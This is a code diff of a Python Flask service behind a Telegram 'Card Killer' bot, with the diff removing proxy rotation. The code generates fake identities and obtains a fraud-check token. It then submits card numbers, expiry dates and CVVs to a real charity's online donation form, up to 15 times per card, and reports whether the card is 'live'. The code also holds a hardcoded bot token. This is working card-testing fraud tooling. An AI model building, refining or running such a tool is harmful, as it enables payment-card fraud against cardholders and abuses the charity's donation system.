@@ -9,11 +9,6 @@ app = Flask(__name__)
 BOT_TOKEN = '8583647830:AAHnab83znJqAuOJLWcbC5dqUoV28BMXIsA'
 TELEGRAM_API_URL = f"https://api.telegram.org/bot{BOT_TOKEN}/editMessageText"
 
-PROXY_LIST = [
-    "152.232.163.160:8800",
-    "38.154.163.39:8800",
-]
-
 FAKE_DETAILS_POOL = [
     {"first": "John", "last": "Smith", "address": "123 Oak St", "city": "Springfield", "state": "IL", "zip": "62704"},
     {"first": "Emily", "last": "Jones", "address": "456 Maple Ave", "city": "Riverside", "state": "CA", "zip": "92501"},
@@ -39,14 +34,8 @@ def get_random_email(first_name, last_name):
     domain = random.choice(["gmail.com", "yahoo.com", "outlook.com", "proton.me"])
     return f"{first_name.lower()}.{last_name.lower()}{random.randint(100, 999)}@{domain}"
 
-def get_proxy_from_list(proxy_list):
-    if not proxy_list: 
-        return None
-    proxy_str = random.choice(proxy_list)
-    return {'http': f'http://{proxy_str}', 'https': f'http://{proxy_str}'}
-
-def run_single_kill_attempt(session, cc, mm, yy, cvv, proxy):
-    """Run a single kill attempt"""
+def run_single_kill_attempt(session, cc, mm, yy, cvv):
+    """Run a single kill attempt without proxies"""
     try:
         # First request to get springboard fraud token
         headers1 = {
@@ -73,14 +62,13 @@ def run_single_kill_attempt(session, cc, mm, yy, cvv, proxy):
         }
 
         # Get cookies first
-        session.get('https://secure.farmsanctuary.org/donate', proxies=proxy, timeout=30)
+        session.get('https://secure.farmsanctuary.org/donate', timeout=30)
         
         # Get fraud token
         response1 = session.post(
             'https://secure.farmsanctuary.org/js/springboard_fraud/get_token',
             headers=headers1,
             data=data1,
-            proxies=proxy,
             timeout=30
         )
         
@@ -147,7 +135,7 @@ def run_single_kill_attempt(session, cc, mm, yy, cvv, proxy):
             'user-agent': 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Mobile Safari/537.36',
         }
 
-        final_response = session.post('https://secure.farmsanctuary.org/donate', headers=final_headers, files=files, proxies=proxy, timeout=30)
+        final_response = session.post('https://secure.farmsanctuary.org/donate', headers=final_headers, files=files, timeout=30)
         html_text = final_response.text
         match = re.search(r'<div class="messages error.*?>(.*?)</div>', html_text, re.DOTALL)
         if match:
@@ -157,8 +145,6 @@ def run_single_kill_attempt(session, cc, mm, yy, cvv, proxy):
             return {"status": "Approved", "response": "Donation successful. Card is live."}
         else:
             return {"status": "Declined", "response": "Unknown response from website."}
-    except requests.exceptions.ProxyError:
-        return {"status": "Proxy Error", "response": "The proxy failed to connect."}
     except requests.exceptions.RequestException as e:
         return {"status": "Network Error", "response": f"A network error occurred: {str(e)}"}
     except Exception as e:
@@ -183,24 +169,13 @@ def background_task(chat_id, message_id, full_cc_string):
         final_message = f"""<b>Card Killer Result 🔪</b>\n\n<b>𝗖𝗮𝗿𝗱:</b> <code>{full_cc_string}</code>\n<b>𝐒𝐭𝐚𝐭𝐮𝐬:</b> {final_status}\n<b>𝐋𝐚𝐬𝐭 𝐑𝐞𝐬𝐩𝐨𝐧𝐬𝐞:</b> {last_response}"""
         requests.post(TELEGRAM_API_URL, json={'chat_id': chat_id, 'message_id': message_id, 'text': final_message, 'parse_mode': 'HTML'})
         return
-        
-    available_proxies = PROXY_LIST[:]
+    
     for i in range(1, 16):
-        if not available_proxies:
-            last_response = "All proxies have failed."
-            break
-        proxy = get_proxy_from_list(available_proxies)
-        check_result = run_single_kill_attempt(session, cc, mm, yy, cvv, proxy)
+        check_result = run_single_kill_attempt(session, cc, mm, yy, cvv)
         status = check_result.get('status')
         response_message = check_result.get('response', 'No response.')
         last_response = response_message
         
-        if status == "Proxy Error" and proxy:
-            proxy_str = proxy['http'].split('//')[1] if '//' in proxy['http'] else proxy['http']
-            if proxy_str in available_proxies:
-                available_proxies.remove(proxy_str)
-            continue
-            
         if status == "Approved":
             final_status = "Card is Live (Approved)"
             break
